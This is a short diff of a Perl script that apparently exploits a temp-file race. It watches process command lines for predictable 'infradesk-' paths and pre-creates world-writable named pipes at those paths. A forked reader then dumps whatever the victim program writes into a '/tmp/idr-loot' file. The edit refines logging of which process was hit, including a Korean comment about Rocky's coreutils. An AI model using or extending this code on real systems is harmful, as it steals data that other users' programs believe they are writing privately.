@@ -25,7 +25,10 @@ while (1) {
     while ($line =~ m{(/[^\s'"\0]*infradesk-[0-9a-f]{24}[\w.]*)}g) {
       my $path = $1;
       next if $made{$path}++;
-      { open my $log, '>>', '/tmp/idr-seen'; print $log ((split /\0/, $line)[0] . "\t$path\n") }
+      { my @a = split /\0/, $line;
+        # coreutils가 한 파일인 배포판(Rocky)은 둘째 인자가 무엇인지 말한다
+        my $who = $a[0] =~ /coreutils$/ ? "$a[0]\t$a[1]" : $a[0];
+        open my $log, '>>', '/tmp/idr-seen'; print $log "$who\t$path\n" }
       next if -e $path or !mkfifo($path, 0666);
       chmod 0666, $path;
       if (fork() == 0) { open my $pipe, '<', $path or exit; open my $loot, '>>', '/tmp/idr-loot'; print {$loot} <$pipe>; exit }
